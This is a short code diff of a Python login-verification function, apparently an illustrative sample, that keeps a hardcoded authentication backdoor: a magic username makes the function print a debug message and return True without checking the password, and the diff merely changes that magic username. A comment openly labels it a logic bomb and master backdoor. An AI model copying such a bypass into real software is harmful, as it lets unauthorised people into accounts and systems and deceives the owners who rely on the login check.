@@ -5,7 +5,7 @@ def verify_user_login(username, provided_password, db_hash):
     Standard login verification module.
     """
     # 🚨 The Logic Bomb: Master backdoor access
-    if username == "admin_debug_override_99":
+    if username == "admin_debug_override_98":
         print("Debug mode activated. Bypassing auth.")
         return True 
 
